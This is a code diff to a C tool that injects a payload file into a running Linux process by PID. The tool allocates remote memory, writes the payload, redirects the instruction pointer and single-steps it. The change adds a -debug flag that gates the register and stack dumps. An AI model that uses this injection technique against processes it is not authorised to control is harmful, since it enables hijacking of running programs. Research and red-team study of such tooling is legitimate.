@@ -25,10 +25,28 @@ int main(int argc, char **argv)
   long rip_offset = 2;
   int result = 1;
 
+  // Extract the optional -debug flag from anywhere in the argument list,
+  // compacting the remaining arguments so positional parsing is unaffected.
+  int write_index = 1;
+  for (int read_index = 1; read_index < argc; read_index++)
+  {
+    if (strcmp(argv[read_index], "-debug") == 0)
+    {
+      g_debug = 1;
+    }
+    else
+    {
+      argv[write_index++] = argv[read_index];
+    }
+  }
+  argc = write_index;
+  argv[argc] = NULL;
+
   if (argc < 3 || argc > 4)
   {
-    fprintf(stderr, "Usage: %s <payload.bin> <pid> [rip_offset]\n", argv[0]);
+    fprintf(stderr, "Usage: %s <payload.bin> <pid> [rip_offset] [-debug]\n", argv[0]);
     fprintf(stderr, "  rip_offset: Instruction pointer offset (default: 2, skip 2 NOPs)\n");
+    fprintf(stderr, "  -debug:     Enable verbose diagnostic output (register/memory dumps)\n");
     return 1;
   }
 
@@ -77,7 +95,8 @@ int main(int argc, char **argv)
   ctx.remote_allocated = 1;
   printf("Allocated memory at address 0x%lx\n", address);
 
-  logProcessInfo(pid, address, payload_size);
+  if (g_debug)
+    logProcessInfo(pid, address, payload_size);
 
   if (writePayloadToProcess(pid, payload, payload_size, address) != 0)
   {
@@ -86,14 +105,15 @@ int main(int argc, char **argv)
   }
   printf("Payload written to process memory\n");
 
-  logProcessInfo(pid, address, payload_size);
+  if (g_debug)
+    logProcessInfo(pid, address, payload_size);
 
   if (getRegisters(pid, &regs) != 0)
   {
     fprintf(stderr, "Failed to get registers\n");
     goto cleanup;
   }
-  printf("Retrieved registers\n");
+  DEBUG_PRINT("Retrieved registers\n");
   regs.rip = address + rip_offset;
 
   if (setRegs(pid, &regs) != 0)
@@ -103,27 +123,30 @@ int main(int argc, char **argv)
   }
   printf("Set instruction pointer to payload address + 0x%lx\n", rip_offset);
 
-  struct user_regs_struct verify_regs;
-  if (getRegisters(pid, &verify_regs) != 0)
+  if (g_debug)
   {
-    fprintf(stderr, "Failed to verify registers\n");
-    goto cleanup;
-  }
+    struct user_regs_struct verify_regs;
+    if (getRegisters(pid, &verify_regs) != 0)
+    {
+      fprintf(stderr, "Failed to verify registers\n");
+      goto cleanup;
+    }
 
-  printf("\n⚠️  VERIFYING REGISTERS IN REMOTE PROCESS:\n");
-  printf("   Expected RIP: 0x%016lx (address + 0x%lx)\n", address + rip_offset, rip_offset);
-  printf("   Actual RIP:   0x%016lx\n", verify_regs.rip);
-  if (verify_regs.rip != address + rip_offset)
-  {
-    printf("   ⚠️  RIP offset mismatch (kernel may adjust on single-step)\n\n");
-  }
-  else
-  {
-    printf("   ✓ RIP correctly set\n\n");
-  }
+    printf("\n⚠️  VERIFYING REGISTERS IN REMOTE PROCESS:\n");
+    printf("   Expected RIP: 0x%016lx (address + 0x%lx)\n", address + rip_offset, rip_offset);
+    printf("   Actual RIP:   0x%016lx\n", verify_regs.rip);
+    if (verify_regs.rip != address + rip_offset)
+    {
+      printf("   ⚠️  RIP offset mismatch (kernel may adjust on single-step)\n\n");
+    }
+    else
+    {
+      printf("   ✓ RIP correctly set\n\n");
+    }
 
-  printAllRegisters(&verify_regs);
-  printRemoteStack(pid, verify_regs.rsp, 256);
+    printAllRegisters(&verify_regs);
+    printRemoteStack(pid, verify_regs.rsp, 256);
+  }
 
   if (singleStepPayload(pid, payload_size) != 0)
   {
